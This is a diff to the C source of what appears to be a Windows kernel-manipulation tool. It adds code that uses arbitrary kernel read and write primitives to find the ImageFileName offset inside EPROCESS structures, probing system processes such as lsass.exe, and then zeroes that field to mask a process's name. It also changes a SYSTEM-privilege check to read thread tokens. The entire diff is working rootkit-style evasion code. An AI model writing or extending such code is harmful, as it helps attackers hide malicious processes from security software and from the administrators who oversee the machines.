@@ -77,7 +77,9 @@ int ft_proc_is_system(ft_ctx* c) {
     int same = 0;
 
     (void)c;
-    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &tok)) return 0;
+    if (!OpenThreadToken(GetCurrentThread(), TOKEN_QUERY, TRUE, &tok)) {
+        if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &tok)) return 0;
+    }
     memset(&u, 0, sizeof u);
     if (GetTokenInformation(tok, TokenUser, u.buf, (DWORD)sizeof u.buf, &sz)) {
         if (CreateWellKnownSid(WinLocalSystemSid, NULL, sysid, &sysid_len)) {
@@ -182,6 +184,98 @@ int ft_proc_find_by_name(ft_ctx* c, const char* name, uint32_t* pid) {
     }
     CloseHandle(snap);
     return found;
+}
+
+static int ft_proc_name_matches(ft_ctx* c, uint64_t ep, uint32_t off,
+                                const char* expected) {
+    uint8_t buf[15];
+    size_t len = strlen(expected);
+    size_t i;
+
+    if (len == 0 || len >= sizeof buf) return 0;
+    if (ft_km_read_bytes(c, ep + off, buf, sizeof buf) == FTR_FAIL) return 0;
+    for (i = 0; i < len; i++) {
+        char a = (char)buf[i];
+        char b = expected[i];
+        if (a >= 'A' && a <= 'Z') a = (char)(a - 'A' + 'a');
+        if (b >= 'A' && b <= 'Z') b = (char)(b - 'A' + 'a');
+        if (a != b) return 0;
+    }
+    if (buf[len] != 0) return 0;
+    return 1;
+}
+
+static uint32_t ft_proc_image_offset_for_build(uint32_t build) {
+    if (build >= 26100) return 0x338;
+    if (build >= 19041) return 0x5a8;
+    return 0;
+}
+
+int ft_proc_image_offset(ft_ctx* c, uint32_t* out) {
+    static const char* probes[] = {
+        "smss.exe", "csrss.exe", "wininit.exe", "services.exe", "lsass.exe", NULL
+    };
+    uint8_t page[0x800];
+    uint32_t off;
+    int i;
+
+    if (!c || !out || !c->sys_ep) return 0;
+    if (c->ep_image_ready) {
+        *out = c->ep_image_off;
+        return c->ep_image_off != 0;
+    }
+    if (ft_km_read_bytes(c, c->sys_ep, page, sizeof page) != FTR_VAL) {
+        off = ft_proc_image_offset_for_build(c->build);
+        if (off == 0) return 0;
+        c->ep_image_off = off;
+        c->ep_image_ready = 1;
+        *out = off;
+        return 1;
+    }
+    for (off = 0; off + 15 <= (uint32_t)sizeof page; off++) {
+        int hits = 0;
+        if (memcmp(page + off, "System", 6) != 0 || page[off + 6] != 0) continue;
+        for (i = 0; probes[i]; i++) {
+            uint32_t pid = 0;
+            uint64_t ep = 0;
+            if (!ft_proc_find_by_name(c, probes[i], &pid) || !pid) continue;
+            if (!ft_proc_find_by_pid(c, pid, &ep) || !ep) continue;
+            if (ft_proc_name_matches(c, ep, off, probes[i])) hits++;
+        }
+        if (hits >= 2) {
+            c->ep_image_off = off;
+            c->ep_image_ready = 1;
+            *out = off;
+            return 1;
+        }
+    }
+    off = ft_proc_image_offset_for_build(c->build);
+    if (off == 0) return 0;
+    c->ep_image_off = off;
+    c->ep_image_ready = 1;
+    *out = off;
+    return 1;
+}
+
+int ft_proc_mask_image(ft_ctx* c, uint64_t eproc) {
+    uint8_t zeros[15];
+    uint32_t off = 0;
+    size_t done = 0;
+
+    if (!c || !eproc) return 0;
+    if (!ft_proc_image_offset(c, &off) || off == 0) return 0;
+    memset(zeros, 0, sizeof zeros);
+    while (done < sizeof zeros) {
+        uint64_t addr = eproc + off + done;
+        size_t chunk = sizeof zeros - done;
+        size_t room = 0x1000 - (size_t)(addr & 0xFFFULL);
+        if (chunk > 8) chunk = 8;
+        if (chunk > room) chunk = room;
+        if (chunk == 0) return 0;
+        if (ft_km_write(c, addr, zeros + done, chunk) != 1) return 0;
+        done += chunk;
+    }
+    return 1;
 }
 
 static uint32_t ft_first_page_limit(uint64_t obj) {
